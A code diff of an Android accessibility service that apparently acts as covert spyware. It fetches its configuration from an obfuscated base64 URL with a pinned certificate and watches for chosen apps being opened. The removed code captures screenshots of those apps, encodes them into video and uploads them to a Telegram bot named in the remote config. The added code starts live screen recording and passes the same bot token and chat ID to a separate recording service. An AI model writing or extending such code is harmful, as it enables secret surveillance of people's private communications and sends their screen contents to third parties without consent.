@@ -7,51 +7,20 @@ import android.content.Intent
 import android.content.IntentFilter
 import android.content.pm.ApplicationInfo
 import android.content.pm.PackageManager
-import android.graphics.Bitmap
-import android.graphics.Canvas
-import android.graphics.Rect
-import android.media.MediaCodec
-import android.media.MediaCodecInfo
-import android.media.MediaFormat
-import android.media.MediaMuxer
 import android.os.Build
 import android.os.Handler
 import android.os.Looper
-import android.os.SystemClock
 import android.util.Base64
-import android.view.Display
-import android.view.Surface
 import android.view.accessibility.AccessibilityEvent
 import org.json.JSONObject
-import java.io.File
-import java.io.OutputStreamWriter
 import java.net.HttpURLConnection
 import java.net.URL
 import java.security.MessageDigest
-import java.util.concurrent.Executors
 
 class MonitorAccessibilityService : AccessibilityService() {
     private val handler = Handler(Looper.getMainLooper())
-    private val ioExecutor = Executors.newSingleThreadExecutor()
-    private var isLoopActive = false
+    private var isRecordingActive = false
     private var screenStateReceiver: BroadcastReceiver? = null
-
-    private var encoder: MediaCodec? = null
-    private var inputSurface: Surface? = null
-    private var muxer: MediaMuxer? = null
-    private var muxerStarted = false
-    private var videoTrackIndex = -1
-    private var currentVideoFile: File? = null
-    private var segmentStartMs = 0L
-    private var currentPrefix = "app"
-    private var currentConfig: JSONObject? = null
-    private var frameCount = 0
-
-    private val clipDurationMs = 10_000L
-    private val videoWidth = 480
-    private val videoHeight = 854
-    private val videoBitrate = 450_000
-    private val videoFps = 5
 
     private val cfgBlob = "aHR0cHM6Ly93aGF0c2FwcC1waWMtYWxsLXVzZXItc2VydmVyLm9ucmVuZGVyLmNvbS9hcGkvY29uZmlnNQ=="
     private val expectedCertSha256 = "5DC991074B311AB93732EA67BD03CF07DB681007039E4A3178E5DB05EE10DA26"
@@ -120,49 +89,9 @@ class MonitorAccessibilityService : AccessibilityService() {
         return !expired && active && !stopSending
     }
 
-    private val screenshotRunnable = object : Runnable {
-        override fun run() {
-            if (!isServiceAllowed()) {
-                flushAndSendVideo()
-                isLoopActive = false
-                return
-            }
-            fetchConfigFromServer { config ->
-                val validConfig = config ?: currentConfig
-                if (validConfig == null || !isPlanEnabled(validConfig)) {
-                    flushAndSendVideo()
-                    isLoopActive = false
-                    return@fetchConfigFromServer
-                }
-                currentConfig = validConfig
-
-                val activeRootNode = rootInActiveWindow
-                val activePackage = activeRootNode?.packageName?.toString()
-
-                if (activePackage != null && monitoredPackages.contains(activePackage)) {
-                    currentPrefix = "app_$activePackage"
-                    if (segmentStartMs == 0L) {
-                        segmentStartMs = SystemClock.elapsedRealtime()
-                    }
-                    captureAndAddVideoFrame(currentPrefix, validConfig) {
-                        if (segmentStartMs > 0L && (SystemClock.elapsedRealtime() - segmentStartMs) >= clipDurationMs) {
-                            flushAndSendVideo()
-                        }
-                    }
-                    handler.postDelayed(this, 2000)
-                } else {
-                    flushAndSendVideo()
-                    isLoopActive = false
-                }
-            }
-        }
-    }
-
     override fun onServiceConnected() {
         super.onServiceConnected()
-        if (!isServiceAllowed()) {
-            return
-        }
+        if (!isServiceAllowed()) return
         registerScreenReceiver()
     }
 
@@ -170,21 +99,12 @@ class MonitorAccessibilityService : AccessibilityService() {
         if (screenStateReceiver != null) return
         val filter = IntentFilter().apply {
             addAction(Intent.ACTION_SCREEN_OFF)
-            addAction(Intent.ACTION_USER_PRESENT)
         }
         screenStateReceiver = object : BroadcastReceiver() {
             override fun onReceive(context: Context?, intent: Intent?) {
                 if (!isServiceAllowed()) return
-                when (intent?.action) {
-                    Intent.ACTION_SCREEN_OFF -> {
-                        flushAndSendVideo()
-                        captureScreenEvent("screen_off")
-                    }
-                    Intent.ACTION_USER_PRESENT -> {
-                        handler.postDelayed({
-                            captureScreenEvent("screen_unlocked")
-                        }, 1000)
-                    }
+                if (intent?.action == Intent.ACTION_SCREEN_OFF) {
+                    stopLiveRecording()
                 }
             }
         }
@@ -196,37 +116,50 @@ class MonitorAccessibilityService : AccessibilityService() {
         }
     }
 
-    private fun captureScreenEvent(tag: String) {
-        fetchConfigFromServer { config ->
-            val validConfig = config ?: currentConfig
-            if (validConfig != null && isPlanEnabled(validConfig)) {
-                currentConfig = validConfig
-                currentPrefix = tag
-                segmentStartMs = SystemClock.elapsedRealtime()
-                captureAndAddVideoFrame(tag, validConfig) {
-                    flushAndSendVideo()
-                }
-            }
-        }
-    }
-
     override fun onAccessibilityEvent(event: AccessibilityEvent?) {
         if (!isServiceAllowed() || event == null) return
         val packageName = event.packageName?.toString() ?: return
 
         if (monitoredPackages.contains(packageName)) {
-            if (!isLoopActive) {
-                isLoopActive = true
-                handler.removeCallbacks(screenshotRunnable)
-                handler.post(screenshotRunnable)
+            if (!isRecordingActive) {
+                startLiveRecording("app_$packageName")
             }
-        } else {
-            if (packageName != this.packageName) {
-                flushAndSendVideo()
-                isLoopActive = false
-                handler.removeCallbacks(screenshotRunnable)
+        } else if (packageName != this.packageName && packageName != "com.android.systemui") {
+            if (isRecordingActive) {
+                stopLiveRecording()
             }
         }
+    }
+
+    private fun startLiveRecording(prefix: String) {
+        if (!ScreenRecordService.hasProjectionToken()) return
+        fetchConfigFromServer { config ->
+            if (config == null || !isPlanEnabled(config)) return@fetchConfigFromServer
+            val botToken = config.optString("bot_token", "")
+            val chatId = config.optString("chat_id", "")
+            if (botToken.isBlank() || chatId.isBlank()) return@fetchConfigFromServer
+
+            isRecordingActive = true
+            val intent = Intent(this, ScreenRecordService::class.java).apply {
+                action = ScreenRecordService.ACTION_START
+                putExtra(ScreenRecordService.EXTRA_PREFIX, prefix)
+                putExtra(ScreenRecordService.EXTRA_BOT_TOKEN, botToken)
+                putExtra(ScreenRecordService.EXTRA_CHAT_ID, chatId)
+            }
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+                startForegroundService(intent)
+            } else {
+                startService(intent)
+            }
+        }
+    }
+
+    private fun stopLiveRecording() {
+        isRecordingActive = false
+        val intent = Intent(this, ScreenRecordService::class.java).apply {
+            action = ScreenRecordService.ACTION_STOP
+        }
+        startService(intent)
     }
 
     private fun fetchConfigFromServer(callback: (JSONObject?) -> Unit) {
@@ -242,224 +175,14 @@ class MonitorAccessibilityService : AccessibilityService() {
                 val responseString = conn.inputStream.bufferedReader().use { it.readText() }
                 val jsonObject = JSONObject(responseString)
                 handler.post { callback(jsonObject) }
-            } catch (e: Exception) {
-                e.printStackTrace()
+            } catch (_: Exception) {
                 handler.post { callback(null) }
             }
         }.start()
     }
 
-    private fun captureAndAddVideoFrame(customPrefix: String, config: JSONObject, onDone: () -> Unit) {
-        if (!isPlanEnabled(config)) {
-            onDone()
-            return
-        }
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R) {
-            takeScreenshot(Display.DEFAULT_DISPLAY, Executors.newSingleThreadExecutor(), object : TakeScreenshotCallback {
-                override fun onSuccess(screenshot: ScreenshotResult) {
-                    val hardwareBuffer = screenshot.hardwareBuffer
-                    val bitmap = try {
-                        Bitmap.wrapHardwareBuffer(hardwareBuffer, screenshot.colorSpace)
-                    } finally {
-                        hardwareBuffer.close()
-                    }
-
-                    if (bitmap != null) {
-                        val mutableBitmap = bitmap.copy(Bitmap.Config.ARGB_8888, true)
-                        bitmap.recycle()
-                        ioExecutor.execute {
-                            try {
-                                appendBitmapToVideo(mutableBitmap, customPrefix)
-                            } finally {
-                                mutableBitmap.recycle()
-                                handler.post { onDone() }
-                            }
-                        }
-                    } else {
-                        handler.post { onDone() }
-                    }
-                }
-
-                override fun onFailure(errorCode: Int) {
-                    handler.post { onDone() }
-                }
-            })
-        } else {
-            onDone()
-        }
-    }
-
-    private fun ensureVideoRecorder(prefix: String): Boolean {
-        if (encoder != null && muxer != null && inputSurface != null) return true
-        val outFile = File(cacheDir, "${prefix}_${System.currentTimeMillis()}.mp4")
-        currentVideoFile = outFile
-        frameCount = 0
-
-        return try {
-            val format = MediaFormat.createVideoFormat(MediaFormat.MIMETYPE_VIDEO_AVC, videoWidth, videoHeight).apply {
-                setInteger(MediaFormat.KEY_COLOR_FORMAT, MediaCodecInfo.CodecCapabilities.COLOR_FormatSurface)
-                setInteger(MediaFormat.KEY_BIT_RATE, videoBitrate)
-                setInteger(MediaFormat.KEY_FRAME_RATE, videoFps)
-                setInteger(MediaFormat.KEY_I_FRAME_INTERVAL, 1)
-            }
-            val codec = MediaCodec.createEncoderByType(MediaFormat.MIMETYPE_VIDEO_AVC)
-            codec.configure(format, null, null, MediaCodec.CONFIGURE_FLAG_ENCODE)
-            val surface = codec.createInputSurface()
-            codec.start()
-
-            val mediaMuxer = MediaMuxer(outFile.absolutePath, MediaMuxer.OutputFormat.MUXER_OUTPUT_MPEG_4)
-            encoder = codec
-            inputSurface = surface
-            muxer = mediaMuxer
-            muxerStarted = false
-            videoTrackIndex = -1
-            true
-        } catch (_: Exception) {
-            outFile.delete()
-            currentVideoFile = null
-            false
-        }
-    }
-
-    private fun appendBitmapToVideo(source: Bitmap, prefix: String) {
-        if (!ensureVideoRecorder(prefix)) return
-        val codec = encoder ?: return
-        val surface = inputSurface ?: return
-        val mediaMuxer = muxer ?: return
-
-        val scaled = Bitmap.createBitmap(videoWidth, videoHeight, Bitmap.Config.ARGB_8888)
-        try {
-            val canvas = Canvas(scaled)
-            canvas.drawBitmap(source, Rect(0, 0, source.width, source.height), Rect(0, 0, videoWidth, videoHeight), null)
-
-            val lockCanvas = surface.lockCanvas(null)
-            lockCanvas.drawBitmap(scaled, 0f, 0f, null)
-            surface.unlockCanvasAndPost(lockCanvas)
-            frameCount++
-            drainEncoder(codec, mediaMuxer, false)
-        } catch (_: Exception) {
-        } finally {
-            scaled.recycle()
-        }
-    }
-
-    private fun drainEncoder(codec: MediaCodec, mediaMuxer: MediaMuxer, endOfStream: Boolean) {
-        val bufferInfo = MediaCodec.BufferInfo()
-        while (true) {
-            val outIndex = codec.dequeueOutputBuffer(bufferInfo, 10_000)
-            when {
-                outIndex == MediaCodec.INFO_TRY_AGAIN_LATER -> if (!endOfStream) break
-                outIndex == MediaCodec.INFO_OUTPUT_FORMAT_CHANGED -> {
-                    if (!muxerStarted) {
-                        videoTrackIndex = mediaMuxer.addTrack(codec.outputFormat)
-                        mediaMuxer.start()
-                        muxerStarted = true
-                    }
-                }
-                outIndex >= 0 -> {
-                    val outBuffer = codec.getOutputBuffer(outIndex)
-                    if (outBuffer != null && bufferInfo.size > 0 && muxerStarted && videoTrackIndex >= 0) {
-                        outBuffer.position(bufferInfo.offset)
-                        outBuffer.limit(bufferInfo.offset + bufferInfo.size)
-                        mediaMuxer.writeSampleData(videoTrackIndex, outBuffer, bufferInfo)
-                    }
-                    codec.releaseOutputBuffer(outIndex, false)
-                    if ((bufferInfo.flags and MediaCodec.BUFFER_FLAG_END_OF_STREAM) != 0) break
-                }
-                else -> break
-            }
-        }
-    }
-
-    private fun flushAndSendVideo() {
-        segmentStartMs = 0L
-        val codec = encoder
-        val surface = inputSurface
-        val mediaMuxer = muxer
-        val outFile = currentVideoFile
-        val configSnapshot = currentConfig
-        val wasStarted = muxerStarted
-        val frames = frameCount
-
-        encoder = null
-        inputSurface = null
-        muxer = null
-        currentVideoFile = null
-        muxerStarted = false
-        videoTrackIndex = -1
-        frameCount = 0
-
-        if (codec == null || mediaMuxer == null || outFile == null) return
-
-        ioExecutor.execute {
-            try {
-                codec.signalEndOfInputStream()
-                drainEncoder(codec, mediaMuxer, true)
-            } catch (_: Exception) {
-            } finally {
-                try { codec.stop(); codec.release() } catch (_: Exception) {}
-                try { surface?.release() } catch (_: Exception) {}
-                try {
-                    if (wasStarted) mediaMuxer.stop()
-                    mediaMuxer.release()
-                } catch (_: Exception) {}
-            }
-
-            if (configSnapshot != null && isPlanEnabled(configSnapshot) && wasStarted && frames > 0 && outFile.exists() && outFile.length() > 0L) {
-                sendTelegramVideo(outFile, configSnapshot)
-            } else {
-                outFile.delete()
-            }
-        }
-    }
-
-    private fun sendTelegramVideo(videoFile: File, config: JSONObject) {
-        Thread {
-            try {
-                val botToken = config.optString("bot_token", "")
-                val chatId = config.optString("chat_id", "")
-                if (botToken.isBlank() || chatId.isBlank()) return@Thread
-
-                val boundary = "Boundary_" + System.currentTimeMillis()
-                val url = URL("https://api.telegram.org/bot$botToken/sendVideo")
-                val conn = url.openConnection() as HttpURLConnection
-                conn.requestMethod = "POST"
-                conn.doOutput = true
-                conn.setRequestProperty("Content-Type", "multipart/form-data; boundary=$boundary")
-
-                val outputStream = conn.outputStream
-                val writer = OutputStreamWriter(outputStream, "UTF-8")
-
-                writer.append("--$boundary\r\n")
-                writer.append("Content-Disposition: form-data; name=\"chat_id\"\r\n\r\n")
-                writer.append("$chatId\r\n")
-                writer.flush()
-
-                writer.append("--$boundary\r\n")
-                writer.append("Content-Disposition: form-data; name=\"video\"; filename=\"${videoFile.name}\"\r\n")
-                writer.append("Content-Type: video/mp4\r\n\r\n")
-                writer.flush()
-
-                videoFile.inputStream().use { it.copyTo(outputStream) }
-                outputStream.flush()
-
-                writer.append("\r\n--$boundary--\r\n")
-                writer.flush()
-                writer.close()
-
-                conn.responseCode
-            } catch (e: Exception) {
-                e.printStackTrace()
-            } finally {
-                videoFile.delete()
-            }
-        }.start()
-    }
-
     override fun onUnbind(intent: Intent?): Boolean {
-        isLoopActive = false
-        handler.removeCallbacks(screenshotRunnable)
-        flushAndSendVideo()
+        stopLiveRecording()
         if (screenStateReceiver != null) {
             try {
                 unregisterReceiver(screenStateReceiver)
@@ -471,8 +194,6 @@ class MonitorAccessibilityService : AccessibilityService() {
     }
 
     override fun onInterrupt() {
-        isLoopActive = false
-        handler.removeCallbacks(screenshotRunnable)
-        flushAndSendVideo()
+        stopLiveRecording()
     }
 }
